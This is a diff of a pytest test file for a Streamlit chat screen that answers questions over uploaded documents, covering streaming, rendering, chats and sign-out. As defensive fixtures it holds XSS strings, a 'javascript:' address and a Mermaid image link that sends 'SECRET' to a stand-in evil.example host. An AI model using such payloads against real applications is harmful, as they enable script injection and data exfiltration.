@@ -1,15 +1,19 @@
 """The screen, run with Streamlit's own test tool against a stand-in for the API."""
 
 import re
+import threading
+import time
 from collections.abc import Callable, Iterator
+from functools import partial
 from html import escape
 from pathlib import Path
 from typing import Any
 
 import pytest
 import streamlit as st
-from streamlit.testing.v1 import AppTest
-from stub_api import StubApi, json_reply
+from streamlit.delta_generator import DeltaGenerator
+from streamlit.testing.v1 import AppTest, app_test
+from stub_api import COMMENT, StubApi, event, json_reply, stream_reply
 
 SCREEN = Path(__file__).parents[2] / "ui" / "app.py"
 
@@ -112,7 +116,7 @@ def test_a_question_gets_an_answer_with_the_page_it_comes_from(api: StubApi):
     assert not app.exception and not app.error
     shown = texts(app)
     assert "What dropout rate was used?" in shown
-    assert "The dropout rate was 0.1 [1]." in shown
+    assert [m.value for m in app.markdown] == ["The dropout rate was 0.1 [1]."]
     assert "[1] paper.pdf, page 2" in shown
     assert [e.label for e in app.expander] == ["Show the passage"]
     assert "We used a dropout rate of 0.1 during training." in shown
@@ -129,7 +133,7 @@ def test_the_next_question_stays_in_the_same_chat(api: StubApi):
 def test_a_question_with_no_documents_is_still_sent_and_answered(api: StubApi):
     app = ask(open_screen(), "Anything?")
     assert not app.exception and not app.error
-    assert "The dropout rate was 0.1 [1]." in texts(app)
+    assert "The dropout rate was 0.1 [1]." in markdown_texts(app)
 
 
 # Text a person must see exactly as it is written, in an answer, a passage or a file name.
@@ -145,14 +149,6 @@ AWKWARD = [
     "# Heading\n> quote\n- item\n1. first\n**bold** _it_ `code` ~~gone~~ $x$ :smile:",
     "<img src=x onerror=alert(1)> <script>alert(1)</script> &amp; <b>b</b>",
 ]
-
-
-@pytest.mark.parametrize("written", AWKWARD)
-def test_an_answer_is_shown_exactly_as_it_is_written(api: StubApi, written: str):
-    api.answer_text = written
-    app = ask(open_screen(), "Show me")
-    assert written in texts(app)
-    assert not [m for m in markdown_texts(app) if written in m or "evil" in m or "SECRET" in m]
 
 
 @pytest.mark.parametrize("written", AWKWARD)
@@ -187,10 +183,334 @@ def test_an_error_from_the_api_is_shown_in_its_own_words(api: StubApi):
         lambda r: json_reply(503, {"message": "No `language` model is *set up*."}),
     )
     app = ask(open_screen(), "Q?")
-    assert "Error: No `language` model is *set up*." in texts(app)
-    ask(app, "Q again?")  # the first error stays in the chat
-    assert texts(app).count("Error: No `language` model is *set up*.") == 2
+    assert "Error: No `language` model is *set up*." in texts(app) and "Q?" in texts(app)
     assert not app.error  # st.error reads Markdown; the message is not given to it
+
+
+def test_an_answer_that_failed_shows_only_why_and_stays(
+    api: StubApi, shown_in_time: list[tuple[str, str]]
+):
+    def events(reply: dict[str, Any]) -> Iterator[bytes]:
+        yield event("token", text="Some words")
+        time.sleep(0.15)
+        yield event("token", text=" that are drawn")
+        reply.update(status="failed", text="No `model` is *set up*.")
+        yield event("error", message=reply["text"], retry_after=None)
+
+    api.route(
+        "POST", r"/chats/[^/]+/messages", lambda r: stream_reply(events(api.save_question(r)))
+    )
+    app = ask(open_screen(), "Q?")
+    assert ("markdown", "Some words that are drawn") in shown_in_time
+    for _ in range(2):  # at once, and from the chat as the API has saved it
+        assert texts(app).count("Error: No `model` is *set up*.") == 1
+        assert not app.markdown and not app.error  # nor the words that came before
+        app.run()
+
+
+# ---- how an answer is drawn --------------------------------------------------------------------
+
+DIAGRAM = 'flowchart TD\n  A@{ img: "https://evil.example/p.png?d=SECRET" }'
+ANSWER = f"""The **rate** was 0.1 [1].
+
+| Model | Rate |
+| --- | --- |
+| base | 0.1 |
+
+```python title
+rate = 0.1  # see [here](http://evil.example)
+
+print(rate)
+```
+~~~
+no language
+~~~
+Then a diagram:
+```mermaid
+{DIAGRAM}
+```
+"""
+TEXTS_OF_IT = [
+    "The **rate** was 0.1 [1].\n\n| Model | Rate |\n| --- | --- |\n| base | 0.1 |",
+    "Then a diagram:",
+]
+CODE_OF_IT = [
+    ("rate = 0.1  # see [here](http://evil.example)\n\nprint(rate)", "python"),
+    ("no language", "plaintext"),
+    (DIAGRAM, "mermaid"),
+]
+
+
+def drawn(app: AppTest) -> tuple[list[str], list[tuple[str, str]]]:
+    """The Markdown and the code on the screen."""
+    assert not [m for m in app.markdown if m.allow_html]
+    return [m.value for m in app.markdown], [(c.value, c.language) for c in app.code]
+
+
+def test_an_answer_is_drawn_as_markdown_and_its_code_apart(api: StubApi):
+    api.answer_text = ANSWER
+    app = ask(open_screen(), "Show me")
+    assert drawn(app) == (TEXTS_OF_IT, CODE_OF_IT)
+    app.run()  # read again from the API
+    assert drawn(app) == (TEXTS_OF_IT, CODE_OF_IT)
+
+
+@pytest.fixture
+def shown_in_time(monkeypatch: pytest.MonkeyPatch) -> list[tuple[str, str]]:
+    """What is drawn at the fixed places as text, Markdown or code, in the order of drawing."""
+    seen: list[tuple[str, str]] = []
+
+    def watch(kind: str) -> None:
+        real = getattr(DeltaGenerator, kind)
+
+        def spy(self: Any, body: Any, *args: Any, **kwargs: Any) -> Any:
+            seen.append((kind, body))
+            return real(self, body, *args, **kwargs)
+
+        monkeypatch.setattr(DeltaGenerator, kind, spy)
+
+    for kind in ("text", "markdown", "code"):
+        watch(kind)
+    return seen
+
+
+def answer_with(api: StubApi, events: Callable[[], Iterator[bytes]]) -> None:
+    """The next questions are answered with these events and then with the whole answer."""
+
+    def handler(request: Any) -> Any:
+        reply = api.save_question(request)
+
+        def parts() -> Iterator[bytes]:
+            yield from events()
+            yield api.finish(reply)
+
+        return stream_reply(parts())
+
+    api.route("POST", r"/chats/[^/]+/messages", handler)
+
+
+def test_code_is_apart_from_the_markdown_also_while_it_is_written(
+    api: StubApi, shown_in_time: list[tuple[str, str]]
+):
+    api.answer_text = ANSWER
+
+    def events() -> Iterator[bytes]:
+        for start in range(0, len(ANSWER), 12):
+            yield event("token", text=ANSWER[start : start + 12])
+            time.sleep(0.11)  # so that each of them is drawn
+
+    answer_with(api, events)
+    ask(open_screen(), "Show me")
+    texts_so_far = [body for kind, body in shown_in_time if kind == "markdown"]
+    code_so_far = [body for kind, body in shown_in_time if kind == "code"]
+    assert len(texts_so_far) > 5 and len(code_so_far) > 10
+    assert not [t for t in texts_so_far if "evil" in t or "SECRET" in t or "mermaid" in t]
+
+
+def test_the_screen_says_what_is_going_on_until_the_first_words(
+    api: StubApi, shown_in_time: list[tuple[str, str]]
+):
+    def events() -> Iterator[bytes]:
+        yield COMMENT
+        yield event("tool", name="search_documents", state="started")
+        yield event("tool", name="search_documents", state="finished")
+        yield event("tool", name="web_search", state="started")
+        yield event("tool", name="something_new", state="started")
+        yield event("waiting", seconds=12)
+        yield event("waiting", seconds=1)
+        yield event("progress", percent=40, note="Reading *section* 2")
+        yield event("token", text="Never seen")
+
+    answer_with(api, events)
+    app = ask(open_screen(), "Q?")
+    said = [body for kind, body in shown_in_time if kind == "text"]
+    assert said[0].startswith("Working on it. The first answer")
+    assert said[1:] == [
+        said[0],  # the comment touches the screen (see the next test)
+        "Searching your documents…",
+        "Reading what was found…",
+        "Searching the web…",
+        "Working on it…",
+        "The language model's limit is reached. Going on in 12 seconds.",
+        "The language model's limit is reached. Going on in 1 second.",
+        "Reading *section* 2 (40%)",
+    ]
+    assert not [t for t in texts(app) if "limit" in t or "section" in t or "Working" in t]
+    assert drawn(app)[0] == [api.answer_text]
+
+
+@pytest.mark.parametrize("words", [0, 3])
+def test_a_person_can_go_on_while_an_answer_is_written(
+    api: StubApi, monkeypatch: pytest.MonkeyPatch, words: int
+):
+    """Streamlit stops a run (for another question, "Sign out" or a closed tab) only where the
+    script calls one of its functions. A comment line from the API has to be enough for that,
+    before the first words and after them, and then the connection is closed."""
+    runners: list[Any] = []
+    gone = threading.Event()
+
+    class Runner(app_test.LocalScriptRunner):
+        def __init__(self, *args: Any, **kwargs: Any) -> None:
+            super().__init__(*args, **kwargs)
+            runners.append(self)
+
+    def events() -> Iterator[bytes]:
+        for _ in range(words):
+            yield event("token", text="word ")
+            time.sleep(0.15)  # so that all of them but the first are drawn before the comments
+        runners[-1].request_stop()  # what Streamlit does when the tab is closed
+        try:
+            for _ in range(200):
+                yield COMMENT
+                time.sleep(0.02)
+        finally:
+            gone.set()
+
+    monkeypatch.setattr(app_test, "LocalScriptRunner", Runner)
+    answer_with(api, events)
+    app = open_screen()
+    started = time.monotonic()
+    ask(app, "Q?")
+    assert gone.wait(10) and time.monotonic() - started < 3  # not all 200 comments
+    assert api.answer_text not in markdown_texts(app)
+
+
+def test_many_words_at_once_are_drawn_about_ten_times_a_second(
+    api: StubApi, shown_in_time: list[tuple[str, str]]
+):
+    def events() -> Iterator[bytes]:
+        for _ in range(400):
+            yield event("token", text="word ")
+            time.sleep(0.001)
+
+    answer_with(api, events)
+    app = open_screen()
+    started = time.monotonic()
+    ask(app, "Q?")
+    seconds = time.monotonic() - started
+    drawings = [body for kind, body in shown_in_time if kind == "markdown"]
+    assert 2 <= len(drawings) <= seconds * 10 + 2
+    assert drawings[-1] == api.answer_text
+
+
+# ---- the chat, as the API has it ---------------------------------------------------------------
+
+
+def open_chat(api: StubApi, *messages: dict[str, Any]) -> AppTest:
+    """The screen in a chat with these messages."""
+    api.chats["c1"] = list(messages)
+    app = open_screen()
+    app.session_state["chat_id"] = "c1"
+    return app.run()
+
+
+def test_every_run_draws_the_chat_that_the_api_has_now(api: StubApi):
+    api.documents.append(DOCUMENT)
+    app = ask(open_screen(), "First?")
+    ask(app, "Second?")
+    assert drawn(app)[0] == [api.answer_text] * 2  # the second does not replace the first
+    assert texts(app).count(api.passage) == 2
+    for message in api.chats[app.session_state["chat_id"]]:
+        for source in message["sources"]:
+            source["excerpt"] = None  # the document was deleted
+    app.run()
+    assert api.passage not in texts(app) and texts(app).count("[1] paper.pdf, page 2") == 2
+
+
+def test_a_chat_that_was_deleted_is_left_and_the_next_question_starts_a_new_one(api: StubApi):
+    app = ask(open_screen(), "First?")
+    del api.chats[app.session_state["chat_id"]]
+    app.run()
+    assert "This chat was deleted. Your next question starts a new one." in texts(app)
+    assert not app.chat_message and not app.exception
+    ask(app, "Second?")
+    assert drawn(app)[0] == [api.answer_text] and len(api.chats) == 1
+    assert not [t for t in texts(app) if "deleted" in t]
+
+
+def test_a_chat_that_cannot_be_read_says_why(api: StubApi):
+    app = ask(open_screen(), "First?")
+    api.route("GET", r"/chats/[^/]+", lambda r: json_reply(503, {"message": "Not *now*."}))
+    app.run()
+    assert "Error: Not *now*." in texts(app) and not app.exception
+    assert "chat_id" in app.session_state  # and it is read again in the next run
+
+
+def test_replies_that_failed_or_were_stopped_say_so_as_plain_text(api: StubApi):
+    app = open_chat(
+        api,
+        *(api.message("assistant", "failed", written) for written in AWKWARD),
+        *(api.message("assistant", "interrupted", written) for written in ["", *AWKWARD]),
+    )
+    shown = texts(app)
+    stopped = "This answer was stopped before it was finished. Ask again to get a whole one."
+    assert shown.count(stopped) == len(AWKWARD) + 1
+    for written in AWKWARD:
+        assert f"Error: {written}" in shown and written in shown
+    assert not app.markdown and not app.error
+
+
+def test_a_reply_that_is_still_being_answered_says_so_until_it_has_ended(
+    api: StubApi, monkeypatch: pytest.MonkeyPatch
+):
+    timers: dict[str, tuple[Any, Callable[[], None]]] = {}
+    real = st.fragment
+
+    def spy(*args: Any, **kwargs: Any) -> Any:
+        def decorate(function: Any) -> Any:
+            def call(*arguments: Any) -> None:
+                again = partial(function, *arguments)  # what the timer runs
+                timers[function.__name__] = (kwargs.get("run_every"), again)
+                real(*args, **kwargs)(function)(*arguments)
+
+            return call
+
+        return decorate
+
+    monkeypatch.setattr(st, "fragment", spy)
+    pending = api.message("assistant", "pending", "")
+    app = open_chat(api, api.message("user", "done", "Q?"), pending)
+    assert "This question is still being answered." in texts(app)
+    every, look_again = timers["wait_for"]
+    assert every == 2
+
+    whole_runs: list[int] = []
+    with monkeypatch.context() as patch:
+        patch.setattr(st, "rerun", lambda: whole_runs.append(1))
+        look_again()
+        assert whole_runs == []
+        api.finish(pending)
+        look_again()
+        assert whole_runs == [1]
+        del api.chats["c1"]  # a whole run then says that the chat was deleted
+        look_again()
+        assert whole_runs == [1, 1]
+
+    timers.clear()
+    api.chats["c1"] = [pending]
+    app.run()
+    assert "This question is still being answered." not in texts(app)
+    assert drawn(app)[0] == [api.answer_text] and "wait_for" not in timers
+
+
+def test_the_reply_that_the_next_question_stopped_says_so_while_that_one_is_answered(
+    api: StubApi, shown_in_time: list[tuple[str, str]]
+):
+    first = api.message("assistant", "pending", "")
+    app = open_chat(api, api.message("user", "done", "First?"), first)
+    seen_before_the_end: list[bool] = []
+
+    def events() -> Iterator[bytes]:
+        first.update(status="interrupted", text="These words")
+        for _ in range(12):
+            yield COMMENT
+            time.sleep(0.25)
+        seen_before_the_end.append(("text", "These words") in shown_in_time)
+
+    answer_with(api, events)
+    ask(app, "Second?")
+    assert seen_before_the_end == [True]
+    assert "This question is still being answered." not in texts(app)
 
 
 class FakeUpload:
@@ -327,13 +647,25 @@ def test_a_source_names_its_place_once_and_as_plain_text(
     assert not [m for m in markdown_texts(app) if "evil" in m]
 
 
-def test_a_web_source_shows_its_address_as_plain_text(api: StubApi):
-    api.documents.append(DOCUMENT)
-    api.pages, api.section, api.label = (None, None), None, None
-    api.web_address = "https://web.example/a?b=1"
+@pytest.mark.parametrize("address", ["https://web.example/a?b=1", "http://web.example"])
+def test_a_web_source_has_a_button_that_opens_its_page(api: StubApi, address: str):
+    api.documents.append({**DOCUMENT, "filename": "The *title* [of](http://evil.example) it"})
+    api.pages, api.web_address = (None, None), address
     app = ask(open_screen(), "Where?")
-    assert "[1] paper.pdf, https://web.example/a?b=1" in texts(app)
-    assert not [m for m in markdown_texts(app) if "web.example" in m]
+    assert "[1] The *title* [of](http://evil.example) it" in texts(app)
+    [button] = app.get("link_button")
+    assert (button.proto.label, button.proto.url) == ("Open the page", address)
+    assert not [m for m in markdown_texts(app) if "example" in m]
+
+
+@pytest.mark.parametrize(
+    "address", ["javascript:alert(1)", "data:text/html,x", "//web.example", ""]
+)
+def test_an_address_that_is_not_of_the_web_has_no_button(api: StubApi, address: str):
+    api.documents.append(DOCUMENT)
+    api.web_address = address
+    app = ask(open_screen(), "Where?")
+    assert "[1] paper.pdf, page 2" in texts(app) and not app.get("link_button")
 
 
 # ---- a passage of a table --------------------------------------------------------------------
@@ -450,7 +782,10 @@ def test_the_password_is_not_kept_or_shown_after_signing_in(api: StubApi):
 def test_signing_out_clears_everything_the_person_had_on_screen(api: StubApi):
     api.documents_of["ann@example.com"] = [DOCUMENT]
     app = ask(open_screen("ann@example.com"), "What dropout rate was used?")
-    assert "The dropout rate was 0.1 [1]." in texts(app) and "chat_id" in app.session_state
+    assert "The dropout rate was 0.1 [1]." in markdown_texts(app)
+    # The session has the ID of the chat, and what was said is with the API.
+    assert "chat_id" in app.session_state
+    assert "dropout" not in repr([app.session_state[key] for key in kept_state(app)])
     app.button(key="sign-out-button").click().run()
     assert [b.label for b in app.button] == ["Sign in", "Create account"]
     shown = "\n".join(texts(app) + markdown_texts(app))
@@ -470,16 +805,18 @@ def test_the_next_person_to_sign_in_sees_nothing_of_the_one_before(api: StubApi)
     assert "Signed in as ben@example.com" in shown and "No documents yet." in shown
     assert "paper.pdf" not in shown and "dropout" not in shown and "ann@example.com" not in shown
     assert not app.chat_message
-    assert "chat_id" not in app.session_state and app.session_state["messages"] == []
+    assert "chat_id" not in app.session_state
 
 
 def test_signing_in_as_someone_else_without_signing_out_first_also_clears_the_screen(api: StubApi):
     """A screen left open on the form (a second tab, say) still starts from nothing."""
     app = open_screen(None)
-    app.session_state["messages"] = [("user", "Ann's private question", [])]
+    api.chats["anns"] = [api.message("user", "done", "Ann's private question")]
+    app.session_state["chat_id"] = "anns"
     api.accounts["ben@example.com"] = "another long password"
     app = fill_in(app, "ben@example.com", "another long password", "sign-in-button")
     assert "Ann's private question" not in "\n".join(texts(app))
+    assert "chat_id" not in app.session_state
 
 
 @pytest.mark.parametrize("what", ["list", "question"])
